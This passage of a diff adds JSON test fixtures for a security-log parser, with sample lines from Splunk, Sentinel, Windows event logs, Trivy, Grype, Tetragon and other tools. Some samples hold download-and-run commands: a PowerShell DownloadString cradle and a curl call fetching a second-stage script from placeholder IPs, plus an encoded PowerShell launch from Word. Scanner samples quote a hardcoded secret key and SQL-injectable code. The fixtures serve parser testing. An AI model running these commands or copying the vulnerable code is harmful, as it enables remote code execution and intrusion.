+    "wantSourceIp": "10.44.12.61"
+  },
+  {
+    "label": "claroty",
+    "line": "{\"alert_id\":\"CTD-2026-0000841\",\"type\":\"Alert\",\"alert_class\":\"Policy Violation\",\"alert_indicator\":\"Unauthorized Conversation\",\"severity\":\"High\",\"description\":\"Unauthorized conversation between Engineering Workstation ENG-WS-03 and Siemens S7-1500 PLC on port 102 (ISO-TSAP) outside of the learned baseline\",\"src_ip\":\"10.24.7.31\",\"dst_ip\":\"10.24.9.12\",\"protocol\":\"S7\",\"site_name\":\"Plant-3 Ashburn\",\"zone\":\"Level 2 - Supervisory\",\"network_id\":1,\"resolved\":false,\"timestamp\":\"2026-08-07T06:41:19Z\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "10.24.7.31"
+  },
+  {
+    "label": "parseBanditJson",
+    "line": "{\"errors\":[],\"generated_at\":\"2026-08-07T10:12:33Z\",\"metrics\":{\"app/settings.py\":{\"CONFIDENCE.HIGH\":0,\"CONFIDENCE.LOW\":0,\"CONFIDENCE.MEDIUM\":1,\"CONFIDENCE.UNDEFINED\":0,\"SEVERITY.HIGH\":0,\"SEVERITY.LOW\":1,\"SEVERITY.MEDIUM\":0,\"SEVERITY.UNDEFINED\":0,\"loc\":118,\"nosec\":0,\"skipped_tests\":0},\"_totals\":{\"CONFIDENCE.HIGH\":0,\"CONFIDENCE.LOW\":0,\"CONFIDENCE.MEDIUM\":1,\"CONFIDENCE.UNDEFINED\":0,\"SEVERITY.HIGH\":0,\"SEVERITY.LOW\":1,\"SEVERITY.MEDIUM\":0,\"SEVERITY.UNDEFINED\":0,\"loc\":4207,\"nosec\":0,\"skipped_tests\":0}},\"results\":[{\"code\":\"26 DEBUG = False\\n27 SECRET_KEY = 'django-insecure-8f2c1d3a4b5e6f7a'\\n28\\n\",\"col_offset\":13,\"end_col_offset\":46,\"filename\":\"app/settings.py\",\"issue_confidence\":\"MEDIUM\",\"issue_cwe\":{\"id\":259,\"link\":\"https://cwe.mitre.org/data/definitions/259.html\"},\"issue_severity\":\"LOW\",\"issue_text\":\"Possible hardcoded password: 'django-insecure-8f2c1d3a4b5e6f7a'\",\"line_number\":27,\"line_range\":[27],\"more_info\":\"https://bandit.readthedocs.io/en/1.7.9/plugins/b105_hardcoded_password_string.html\",\"test_id\":\"B105\",\"test_name\":\"hardcoded_password_string\"}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseSplunkESJson",
+    "line": "{\"_time\":\"2026-08-07T08:15:00.000-07:00\",\"event_id\":\"8F4A1C2E-3B7D-4E9A-A1F2-5C6D7E8F9A0B@@notable@@a3f5c9d21b7e4f6a8c0d2e4f6a8b0c1d\",\"search_name\":\"Access - Brute Force Access Behavior Detected - Rule\",\"rule_name\":\"Brute Force Access Behavior Detected\",\"rule_title\":\"Brute Force Access Behavior Detected\",\"rule_description\":\"Detects one source generating excessive failed authentications followed by a success.\",\"security_domain\":\"access\",\"severity\":\"high\",\"urgency\":\"high\",\"priority\":\"high\",\"status\":\"1\",\"status_label\":\"New\",\"status_group\":\"New\",\"owner\":\"unassigned\",\"src\":\"203.0.113.201\",\"dest\":\"10.14.3.22\",\"user\":\"m.reyes\",\"host\":\"bastion-01.corp.example.com\",\"app\":\"SplunkEnterpriseSecuritySuite\",\"index\":\"notable\",\"sourcetype\":\"stash\",\"risk_score\":72,\"drilldown_search\":\"| from datamodel:\\\"Authentication\\\".\\\"Authentication\\\"\",\"orig_sourcetype\":\"linux_secure\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "nxlog-windows-event",
+    "line": "{\"EventTime\":\"2026-08-07 11:07:55\",\"Hostname\":\"DC01.corp.example.com\",\"Keywords\":\"-9214364837600034816\",\"EventType\":\"AUDIT_SUCCESS\",\"SeverityValue\":2,\"Severity\":\"INFO\",\"EventID\":4720,\"SourceName\":\"Microsoft-Windows-Security-Auditing\",\"ProviderGuid\":\"{54849625-5478-4994-A5BA-3E3B0328C30D}\",\"Version\":0,\"Task\":13824,\"OpcodeValue\":0,\"RecordNumber\":884930,\"ProcessID\":712,\"ThreadID\":3960,\"Channel\":\"Security\",\"Category\":\"User Account Management\",\"Opcode\":\"Info\",\"TargetUserName\":\"svc_deploy\",\"TargetDomainName\":\"CORP\",\"TargetSid\":\"S-1-5-21-1004336348-1177238915-682003330-5417\",\"SubjectUserSid\":\"S-1-5-21-1004336348-1177238915-682003330-500\",\"SubjectUserName\":\"Administrator\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3e7a41\",\"PrivilegeList\":\"-\",\"SamAccountName\":\"svc_deploy\",\"DisplayName\":\"-\",\"UserPrincipalName\":\"svc_deploy@corp.example.com\",\"UserAccountControl\":\"%%2080\\n\\t\\t%%2082\\n\\t\\t%%2084\",\"Message\":\"A user account was created.\\r\\n\\r\\nSubject:\\r\\n\\tSecurity ID:\\t\\tCORP\\\\Administrator\",\"EventReceivedTime\":\"2026-08-07 11:07:56\",\"SourceModuleName\":\"eventlog\",\"SourceModuleType\":\"im_msvistalog\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseWindowsPowerShellJson",
+    "line": "{\"EventTime\":\"2026-08-07 17:44:09\",\"Hostname\":\"WKS-4412.corp.example.com\",\"Keywords\":\"0x0\",\"EventType\":\"WARNING\",\"SeverityValue\":3,\"Severity\":\"WARNING\",\"EventID\":4104,\"SourceName\":\"Microsoft-Windows-PowerShell\",\"ProviderGuid\":\"{A0C1853B-5C40-4B15-8766-3CF1C58F985A}\",\"Version\":1,\"Task\":2,\"OpcodeValue\":15,\"RecordNumber\":88213,\"ExecutionProcessID\":6104,\"ExecutionThreadID\":5288,\"Channel\":\"Microsoft-Windows-PowerShell/Operational\",\"Domain\":\"CORP\",\"AccountName\":\"jdoe\",\"UserID\":\"S-1-5-21-1004336348-1177238915-682003330-1189\",\"AccountType\":\"User\",\"Opcode\":\"On create calls\",\"MessageNumber\":1,\"MessageTotal\":1,\"ScriptBlockText\":\"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.66/stage2.ps1')\",\"ScriptBlockId\":\"4f3c1d2e-5a6b-4c7d-8e9f-0a1b2c3d4e5f\",\"Path\":\"\",\"Message\":\"Creating Scriptblock text (1 of 1):\\nIEX (New-Object Net.WebClient).DownloadString('http://203.0.113.66/stage2.ps1')\",\"EventReceivedTime\":\"2026-08-07 17:44:10\",\"SourceModuleName\":\"eventlog\",\"SourceModuleType\":\"im_msvistalog\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "azure-sentinel",
+    "line": "{\"id\":\"/subscriptions/9c4f1a20-3b77-4e51-a0d6-2f18b7c4e991/resourceGroups/rg-soc-prod/providers/Microsoft.OperationalInsights/workspaces/law-soc-prod/providers/Microsoft.SecurityInsights/Incidents/6f2b1a8e-0d3c-4c77-9a41-b8e5d2f10c34\",\"name\":\"6f2b1a8e-0d3c-4c77-9a41-b8e5d2f10c34\",\"type\":\"Microsoft.SecurityInsights/Incidents\",\"etag\":\"\\\"0100af2c-0000-0100-0000-66b2c1f10000\\\"\",\"properties\":{\"title\":\"Sign-in from an anonymous IP address followed by mailbox forwarding rule creation\",\"description\":\"A user signed in from an anonymised proxy and then created an inbox forwarding rule.\",\"severity\":\"High\",\"status\":\"New\",\"classification\":\"Undetermined\",\"incidentNumber\":4821,\"createdTimeUtc\":\"2026-08-05T14:22:11.7431422Z\",\"lastModifiedTimeUtc\":\"2026-08-05T14:22:12.1094771Z\",\"firstActivityTimeUtc\":\"2026-08-05T13:58:02Z\",\"lastActivityTimeUtc\":\"2026-08-05T14:11:47Z\",\"labels\":[],\"owner\":{\"objectId\":null,\"email\":null,\"assignedTo\":null,\"userPrincipalName\":null},\"providerName\":\"Azure Sentinel\",\"providerIncidentId\":\"4821\",\"relatedAnalyticRuleIds\":[\"/subscriptions/9c4f1a20-3b77-4e51-a0d6-2f18b7c4e991/resourceGroups/rg-soc-prod/providers/Microsoft.OperationalInsights/workspaces/law-soc-prod/providers/Microsoft.SecurityInsights/alertRules/1c9a77b3-5f2e-4b0a-9f21-3d7c6e0a8f55\"],\"additionalData\":{\"alertsCount\":2,\"bookmarksCount\":0,\"commentsCount\":0,\"alertProductNames\":[\"Microsoft Entra ID Protection\",\"Microsoft Defender for Cloud Apps\"],\"tactics\":[\"InitialAccess\",\"Persistence\"]},\"incidentUrl\":\"https://portal.azure.com/#asset/Microsoft_Azure_Security_Insights/Incident/subscriptions/9c4f1a20-3b77-4e51-a0d6-2f18b7c4e991/resourceGroups/rg-soc-prod/providers/Microsoft.OperationalInsights/workspaces/law-soc-prod/providers/Microsoft.SecurityInsights/Incidents/6f2b1a8e-0d3c-4c77-9a41-b8e5d2f10c34\"}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "grafana-loki-json",
+    "line": "{\"streams\":[{\"stream\":{\"job\":\"nginx\",\"host\":\"web-edge-02.prod.example.net\",\"filename\":\"/var/log/nginx/error.log\",\"env\":\"prod\"},\"values\":[[\"1786004551000000000\",\"level=error ts=2026-08-06T08:22:31Z msg=\\\"upstream timed out (110: Connection timed out) while reading response header from upstream\\\" client=203.0.113.77 server=api.example.com request=\\\"GET /v1/orders HTTP/1.1\\\" upstream=\\\"http://10.4.2.19:8080/v1/orders\\\"\"],[\"1786004553000000000\",\"level=info ts=2026-08-06T08:22:33Z msg=\\\"upstream recovered\\\" upstream=\\\"http://10.4.2.19:8080\\\"\"]]}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "linode",
+    "line": "{\"id\":842731,\"action\":\"linode_delete\",\"created\":\"2026-08-05T18:03:44\",\"duration\":0,\"entity\":{\"id\":58201743,\"label\":\"prod-db-replica-02\",\"type\":\"linode\",\"url\":\"/v4/linode/instances/58201743\"},\"percent_complete\":100,\"rate\":null,\"read\":true,\"seen\":true,\"secondary_entity\":null,\"status\":\"finished\",\"time_remaining\":null,\"username\":\"ops-jmartinez\",\"message\":null}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseBrakemanJson",
+    "line": "{\"scan_info\":{\"app_path\":\"/srv/apps/storefront\",\"rails_version\":\"7.1.3.4\",\"security_warnings\":1,\"start_time\":\"2026-08-05 22:11:04 +0000\",\"end_time\":\"2026-08-05 22:11:19 +0000\",\"duration\":15.21,\"checks_performed\":[\"BasicAuth\",\"CrossSiteScripting\",\"SQL\",\"MassAssignment\"],\"number_of_controllers\":24,\"number_of_models\":41,\"number_of_templates\":118,\"ruby_version\":\"3.2.2\",\"brakeman_version\":\"6.1.2\"},\"warnings\":[{\"warning_type\":\"SQL Injection\",\"warning_code\":0,\"fingerprint\":\"a1f0c3d2e4b5968778695a4b3c2d1e0f9a8b7c6d5e4f30211203344556677889\",\"check_name\":\"SQL\",\"message\":\"Possible SQL injection\",\"file\":\"app/models/order.rb\",\"line\":88,\"link\":\"https://brakemanscanner.org/docs/warning_types/sql_injection/\",\"code\":\"Order.where(\\\"customer_id = #{params[:id]}\\\")\",\"render_path\":null,\"location\":{\"type\":\"method\",\"class\":\"Order\",\"method\":\"search\"},\"user_input\":\"params[:id]\",\"confidence\":\"High\",\"cwe_id\":[89]}],\"ignored_warnings\":[],\"errors\":[],\"obsolete\":[]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseDigiCertJson",
+    "line": "{\"id\":2145098,\"certificate\":{\"id\":3011882,\"thumbprint\":\"9F2B47C1A0D5E68F3B21C4907AE5D3B6F1029C84\",\"serial_number\":\"0A1B2C3D4E5F60718293A4B5C6D7E8F9\",\"common_name\":\"payments.example.com\",\"dns_names\":[\"payments.example.com\",\"www.payments.example.com\"],\"date_created\":\"2026-08-04T15:02:11+00:00\",\"valid_from\":\"2026-08-04\",\"valid_till\":\"2027-09-05\",\"signature_hash\":\"sha256\",\"key_size\":2048,\"ca_cert\":{\"id\":\"0194b6a1a03f3b8f6e0e4e4b7f0dc7f1\",\"name\":\"DigiCert Global G2 TLS RSA SHA256 2020 CA1\"},\"organization\":{\"id\":118203}},\"status\":\"issued\",\"is_renewal\":false,\"date_created\":\"2026-08-04T14:58:33+00:00\",\"organization\":{\"id\":118203,\"name\":\"Example Corp\"},\"validity_years\":1,\"container\":{\"id\":90210,\"name\":\"Example Corp\",\"is_active\":true},\"product\":{\"group_name\":\"ssl_certificate\",\"name_id\":\"ssl_securesite_flex\",\"name\":\"Secure Site OV\",\"type\":\"ssl_certificate\"},\"product_name_id\":\"ssl_securesite_flex\",\"requests\":[{\"id\":2201931,\"date\":\"2026-08-04T14:58:33+00:00\",\"type\":\"new_request\",\"status\":\"approved\",\"comments\":\"\",\"name\":\"Marcus Feldt\"}],\"user\":{\"id\":881203,\"first_name\":\"Marcus\",\"last_name\":\"Feldt\",\"email\":\"marcus.feldt@example.com\"},\"payment_method\":\"balance\",\"disable_renewal_notifications\":false}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parsePaloAltoPanoramaJson",
+    "line": "{\"receive_time\":\"2026/08/06 09:33:12\",\"serial\":\"013201004215\",\"type\":\"THREAT\",\"subtype\":\"vulnerability\",\"time_generated\":\"2026/08/06 09:33:10\",\"src\":\"203.0.113.145\",\"dst\":\"10.14.22.30\",\"natsrc\":\"0.0.0.0\",\"natdst\":\"0.0.0.0\",\"rule\":\"Inbound-Web-DMZ\",\"srcuser\":\"\",\"dstuser\":\"\",\"app\":\"web-browsing\",\"zone_from\":\"Untrust\",\"zone_to\":\"DMZ\",\"inbound_if\":\"ethernet1/1\",\"outbound_if\":\"ethernet1/2\",\"sessionid\":184423,\"srcport\":51422,\"dstport\":443,\"proto\":\"tcp\",\"action\":\"reset-both\",\"threatid\":\"Apache Log4j Remote Code Execution Vulnerability(91991)\",\"category\":\"any\",\"severity\":\"critical\",\"direction\":\"client-to-server\",\"device_name\":\"PA-3260-DC1\",\"vsys\":\"vsys1\",\"logset\":\"Panorama-HTTP\",\"srcloc\":\"Netherlands\",\"dstloc\":\"10.0.0.0-10.255.255.255\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.145"
+  },
+  {
+    "label": "trivy-json",
+    "line": "{\"SchemaVersion\":2,\"CreatedAt\":\"2026-08-06T09:12:44.113247Z\",\"ArtifactName\":\"registry.example.com/platform/checkout-api:1.42.0\",\"ArtifactType\":\"container_image\",\"Metadata\":{\"OS\":{\"Family\":\"debian\",\"Name\":\"12.5\"},\"ImageID\":\"sha256:4f1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f8\",\"DiffIDs\":[\"sha256:aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899\"],\"RepoTags\":[\"registry.example.com/platform/checkout-api:1.42.0\"],\"RepoDigests\":[\"registry.example.com/platform/checkout-api@sha256:2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f80912\"]},\"Results\":[{\"Target\":\"registry.example.com/platform/checkout-api:1.42.0 (debian 12.5)\",\"Class\":\"os-pkgs\",\"Type\":\"debian\",\"Vulnerabilities\":[{\"VulnerabilityID\":\"CVE-2024-2961\",\"PkgID\":\"libc6@2.36-9+deb12u7\",\"PkgName\":\"libc6\",\"InstalledVersion\":\"2.36-9+deb12u7\",\"FixedVersion\":\"2.36-9+deb12u8\",\"Status\":\"fixed\",\"Layer\":{\"Digest\":\"sha256:aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899\",\"DiffID\":\"sha256:aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899\"},\"SeveritySource\":\"debian\",\"PrimaryURL\":\"https://avd.aquasec.com/nvd/cve-2024-2961\",\"DataSource\":{\"ID\":\"debian\",\"Name\":\"Debian Security Tracker\",\"URL\":\"https://salsa.debian.org/security-tracker-team/security-tracker\"},\"Title\":\"glibc: Out of bounds write in iconv may lead to remote code execution\",\"Description\":\"The iconv() function in the GNU C Library may overflow the output buffer by up to 4 bytes when converting strings to the ISO-2022-CN-EXT charset.\",\"Severity\":\"CRITICAL\",\"CweIDs\":[\"CWE-787\"],\"CVSS\":{\"nvd\":{\"V3Vector\":\"CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H\",\"V3Score\":8.1}},\"PublishedDate\":\"2024-04-17T16:15:09.71Z\",\"LastModifiedDate\":\"2024-08-01T13:49:15.663Z\"},{\"VulnerabilityID\":\"CVE-2023-45853\",\"PkgID\":\"zlib1g@1:1.2.13.dfsg-1\",\"PkgName\":\"zlib1g\",\"InstalledVersion\":\"1:1.2.13.dfsg-1\",\"Status\":\"will_not_fix\",\"SeveritySource\":\"debian\",\"PrimaryURL\":\"https://avd.aquasec.com/nvd/cve-2023-45853\",\"Title\":\"zlib: integer overflow and resultant heap-based buffer overflow in zipOpenNewFileInZip4_6\",\"Severity\":\"HIGH\",\"PublishedDate\":\"2023-10-14T02:15:09.087Z\",\"LastModifiedDate\":\"2024-06-21T19:15:26.163Z\"}]}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseWindowsProcessCreateJson",
+    "line": "{\"EventTime\":\"2026-08-06 13:05:41\",\"Hostname\":\"WKSTN-4471.corp.example.com\",\"Keywords\":\"9232379236109516800\",\"EventType\":\"AUDIT_SUCCESS\",\"SeverityValue\":2,\"Severity\":\"INFO\",\"EventID\":4688,\"SourceName\":\"Microsoft-Windows-Security-Auditing\",\"ProviderGuid\":\"{54849625-5478-4994-A5BA-3E3B0328C30D}\",\"Task\":13312,\"RecordNumber\":88213441,\"ProcessID\":4,\"ThreadID\":88,\"Channel\":\"Security\",\"Category\":\"Process Creation\",\"Opcode\":\"Info\",\"SubjectUserSid\":\"S-1-5-21-3623811015-3361044348-30300820-1147\",\"SubjectUserName\":\"a.okafor\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3e7f21\",\"NewProcessId\":\"0x1a44\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"TokenElevationType\":\"%%1936\",\"MandatoryLabel\":\"S-1-16-8192\",\"ProcessId\":\"0x9c4\",\"CommandLine\":\"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA\",\"TargetUserSid\":\"S-1-0-0\",\"ParentProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\WINWORD.EXE\",\"Message\":\"A new process has been created.\\r\\n\\r\\nCreator Subject:\\r\\n\\tSecurity ID:\\t\\tCORP\\\\a.okafor\\r\\n\\tAccount Name:\\t\\ta.okafor\\r\\n\\tAccount Domain:\\t\\tCORP\\r\\n\\tLogon ID:\\t\\t0x3E7F21\",\"EventReceivedTime\":\"2026-08-06 13:05:42\",\"SourceModuleName\":\"eventlog\",\"SourceModuleType\":\"im_msvistalog\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "bigpanda-json",
+    "line": "{\"incident\":{\"id\":\"6f2a1c9e4b7d5a3f0c8e11d2\",\"active\":true,\"status\":\"critical\",\"severity\":\"critical\",\"start\":1741701733,\"end\":null,\"changed_at\":1741701798,\"updated_at\":1741701798,\"assignee\":null,\"environments\":[\"Production\"],\"folders\":[\"active\"],\"description\":\"CPU load average above 20 on web-prod-04.acme.internal\",\"source_systems\":[\"nagios\",\"datadog\"],\"alerts\":[{\"id\":\"8b1d...\",\"status\":\"critical\",\"host\":\"web-prod-04.acme.internal\",\"check\":\"CPU Load\",\"source_system\":\"nagios\",\"start\":1741701733}],\"tags\":[{\"name\":\"host\",\"value\":[\"web-prod-04.acme.internal\"]}]}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "container-scan",
+    "line": "{\"vulnerability\":{\"id\":\"CVE-2023-4911\",\"dataSource\":\"https://nvd.nist.gov/vuln/detail/CVE-2023-4911\",\"namespace\":\"ubuntu:distro:ubuntu:22.04\",\"severity\":\"High\",\"urls\":[\"https://ubuntu.com/security/CVE-2023-4911\"],\"description\":\"A buffer overflow was discovered in the GNU C Library's dynamic loader ld.so while processing the GLIBC_TUNABLES environment variable.\",\"cvss\":[],\"fix\":{\"versions\":[\"2.35-0ubuntu3.4\"],\"state\":\"fixed\"},\"advisories\":[]},\"relatedVulnerabilities\":[{\"id\":\"CVE-2023-4911\",\"namespace\":\"nvd:cpe\",\"severity\":\"High\"}],\"matchDetails\":[{\"type\":\"exact-direct-match\",\"matcher\":\"dpkg-matcher\",\"searchedBy\":{\"distro\":{\"type\":\"ubuntu\",\"version\":\"22.04\"},\"namespace\":\"ubuntu:distro:ubuntu:22.04\",\"package\":{\"name\":\"glibc\",\"version\":\"2.35-0ubuntu3.1\"}},\"found\":{\"versionConstraint\":\"< 2.35-0ubuntu3.4 (deb)\",\"vulnerabilityID\":\"CVE-2023-4911\"}}],\"artifact\":{\"id\":\"9f2b1c4d7e0a3b6c\",\"name\":\"libc6\",\"version\":\"2.35-0ubuntu3.1\",\"type\":\"deb\",\"locations\":[{\"path\":\"/usr/share/doc/libc6/copyright\",\"layerID\":\"sha256:6e909acdb790c5a1989d9cfc795fda5a246ad6664bb27b5c688e2b734b2c5fad\"}],\"language\":\"\",\"licenses\":[\"GPL-2.0\",\"LGPL-2.1\"],\"cpes\":[\"cpe:2.3:a:libc6:libc6:2.35-0ubuntu3.1:*:*:*:*:*:*:*\"],\"purl\":\"pkg:deb/ubuntu/libc6@2.35-0ubuntu3.1?arch=amd64&distro=ubuntu-22.04\",\"upstreams\":[{\"name\":\"glibc\"}]}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "grype-json",
+    "line": "{\"matches\":[{\"vulnerability\":{\"id\":\"CVE-2023-4911\",\"severity\":\"Critical\",\"namespace\":\"ubuntu:distro:ubuntu:22.04\",\"fix\":{\"versions\":[\"2.35-0ubuntu3.4\"],\"state\":\"fixed\"}},\"artifact\":{\"name\":\"libc6\",\"version\":\"2.35-0ubuntu3.1\",\"type\":\"deb\",\"purl\":\"pkg:deb/ubuntu/libc6@2.35-0ubuntu3.1?arch=amd64&distro=ubuntu-22.04\"}},{\"vulnerability\":{\"id\":\"CVE-2023-38545\",\"severity\":\"High\",\"namespace\":\"ubuntu:distro:ubuntu:22.04\",\"fix\":{\"versions\":[\"7.81.0-1ubuntu1.15\"],\"state\":\"fixed\"}},\"artifact\":{\"name\":\"curl\",\"version\":\"7.81.0-1ubuntu1.14\",\"type\":\"deb\",\"purl\":\"pkg:deb/ubuntu/curl@7.81.0-1ubuntu1.14?arch=amd64&distro=ubuntu-22.04\"}},{\"vulnerability\":{\"id\":\"CVE-2022-3715\",\"severity\":\"Low\",\"namespace\":\"ubuntu:distro:ubuntu:22.04\",\"fix\":{\"versions\":[],\"state\":\"not-fixed\"}},\"artifact\":{\"name\":\"bash\",\"version\":\"5.1-6ubuntu1\",\"type\":\"deb\",\"purl\":\"pkg:deb/ubuntu/bash@5.1-6ubuntu1?arch=amd64&distro=ubuntu-22.04\"}}],\"source\":{\"type\":\"image\",\"target\":{\"userInput\":\"registry.acme.com/payments-api:1.4.2\",\"imageID\":\"sha256:2b7d6430f78dcbbfa4a95f0e1e2d33a7f1e5b8c9a0d1e2f3a4b5c6d7e8f90123\",\"manifestDigest\":\"sha256:9c3e0b1a2d4f6e8c0a1b2c3d4e5f60718293a4b5c6d7e8f90123456789abcdef\",\"mediaType\":\"application/vnd.docker.distribution.manifest.v2+json\",\"tags\":[\"registry.acme.com/payments-api:1.4.2\"],\"imageSize\":128374621,\"os\":\"linux\",\"architecture\":\"amd64\"}},\"distro\":{\"name\":\"ubuntu\",\"version\":\"22.04\",\"idLike\":[\"debian\"]},\"descriptor\":{\"name\":\"grype\",\"version\":\"0.74.7\",\"db\":{\"built\":\"2025-03-11T01:26:26Z\",\"schemaVersion\":5,\"checksum\":\"sha256:aa11bb22cc33\",\"error\":null},\"timestamp\":\"2025-03-11T09:14:02.482913-05:00\"}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "opentelemetry-json",
+    "line": "{\"resourceSpans\":[{\"resource\":{\"attributes\":[{\"key\":\"service.name\",\"value\":{\"stringValue\":\"checkout-api\"}},{\"key\":\"service.namespace\",\"value\":{\"stringValue\":\"storefront\"}},{\"key\":\"deployment.environment\",\"value\":{\"stringValue\":\"production\"}},{\"key\":\"host.name\",\"value\":{\"stringValue\":\"checkout-api-6f9c7d5b4-2xk8p\"}},{\"key\":\"telemetry.sdk.language\",\"value\":{\"stringValue\":\"java\"}},{\"key\":\"telemetry.sdk.version\",\"value\":{\"stringValue\":\"1.35.0\"}}]},\"scopeSpans\":[{\"scope\":{\"name\":\"io.opentelemetry.spring-webmvc-6.0\",\"version\":\"2.1.0-alpha\"},\"spans\":[{\"traceId\":\"5b8efff798038103d269b633813fc60c\",\"spanId\":\"eee19b7ec3c1b174\",\"parentSpanId\":\"eee19b7ec3c1b173\",\"name\":\"POST /api/v1/checkout\",\"kind\":2,\"startTimeUnixNano\":\"1741701733123456789\",\"endTimeUnixNano\":\"1741701733987654321\",\"attributes\":[{\"key\":\"http.request.method\",\"value\":{\"stringValue\":\"POST\"}},{\"key\":\"url.path\",\"value\":{\"stringValue\":\"/api/v1/checkout\"}},{\"key\":\"http.response.status_code\",\"value\":{\"intValue\":\"500\"}},{\"key\":\"server.address\",\"value\":{\"stringValue\":\"checkout.acme.internal\"}}],\"events\":[{\"timeUnixNano\":\"1741701733980000000\",\"name\":\"exception\",\"attributes\":[{\"key\":\"exception.type\",\"value\":{\"stringValue\":\"java.sql.SQLTransientConnectionException\"}}]}],\"status\":{\"code\":2,\"message\":\"HikariPool-1 - Connection is not available, request timed out after 30000ms\"}}],\"schemaUrl\":\"https://opentelemetry.io/schemas/1.24.0\"}]}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseAnchoreJson",
+    "line": "{\"imageDigest\":\"sha256:9c3e0b1a2d4f6e8c0a1b2c3d4e5f60718293a4b5c6d7e8f90123456789abcdef\",\"vulnerability_type\":\"all\",\"vulnerabilities\":[{\"vuln\":\"CVE-2023-4911\",\"severity\":\"High\",\"package\":\"libc6-2.35-0ubuntu3.1\",\"package_name\":\"libc6\",\"package_version\":\"2.35-0ubuntu3.1\",\"package_type\":\"dpkg\",\"package_path\":\"pkgdb\",\"fix\":\"2.35-0ubuntu3.4\",\"feed\":\"vulnerabilities\",\"feed_group\":\"ubuntu:22.04\",\"url\":\"https://ubuntu.com/security/CVE-2023-4911\",\"will_not_fix\":false,\"nvd_data\":[]},{\"vuln\":\"CVE-2023-38545\",\"severity\":\"High\",\"package\":\"curl-7.81.0-1ubuntu1.14\",\"package_name\":\"curl\",\"package_version\":\"7.81.0-1ubuntu1.14\",\"package_type\":\"dpkg\",\"package_path\":\"pkgdb\",\"fix\":\"7.81.0-1ubuntu1.15\",\"feed\":\"vulnerabilities\",\"feed_group\":\"ubuntu:22.04\",\"url\":\"https://ubuntu.com/security/CVE-2023-38545\",\"will_not_fix\":false,\"nvd_data\":[]}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseTetragonJson",
+    "line": "{\"process_exec\":{\"process\":{\"exec_id\":\"Z2tlLXRldHJhZ29uLWRlbW8tZGVmYXVsdC1wb29sLTdjZjViNGQ5LXI0bms6MTM2OTQ0MDAwMDAwMDoxNzQ0ODg=\",\"pid\":174488,\"uid\":0,\"cwd\":\"/\",\"binary\":\"/usr/bin/curl\",\"arguments\":\"http://203.0.113.200:8080/stage2.sh\",\"flags\":\"execve rootcwd clone\",\"start_time\":\"2025-03-11T14:02:13.123456789Z\",\"auid\":4294967295,\"pod\":{\"namespace\":\"storefront\",\"name\":\"payments-api-6f9c7d5b4-2xk8p\",\"container\":{\"id\":\"containerd://8c1f2e3d4a5b6c7d8e9f0112233445566778899aabbccddeeff001122334455\",\"name\":\"payments-api\",\"image\":{\"id\":\"sha256:2b7d6430f78dcbbfa4a95f0e1e2d33a7f1e5b8c9a0d1e2f3a4b5c6d7e8f90123\",\"name\":\"registry.acme.com/payments-api:1.4.2\"},\"start_time\":\"2025-03-11T13:47:02Z\",\"pid\":41},\"pod_labels\":{\"app\":\"payments-api\"},\"workload\":\"payments-api\",\"workload_kind\":\"Deployment\"},\"docker\":\"8c1f2e3d4a5b6c7\",\"parent_exec_id\":\"Z2tlLXRldHJhZ29uLWRlbW8tZGVmYXVsdC1wb29sLTdjZjViNGQ5LXI0bms6MTM2OTIzMDAwMDAwMDoxNzQ0MDE=\",\"tid\":174488},\"parent\":{\"exec_id\":\"Z2tlLXRldHJhZ29uLWRlbW8tZGVmYXVsdC1wb29sLTdjZjViNGQ5LXI0bms6MTM2OTIzMDAwMDAwMDoxNzQ0MDE=\",\"pid\":174401,\"uid\":0,\"cwd\":\"/\",\"binary\":\"/bin/sh\",\"arguments\":\"-c\",\"flags\":\"execve rootcwd clone\",\"start_time\":\"2025-03-11T14:02:12.884000000Z\",\"auid\":4294967295}},\"node_name\":\"gke-acme-prod-default-pool-7cf5b4d9-r4nk\",\"time\":\"2025-03-11T14:02:13.123456789Z\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "twistlock",
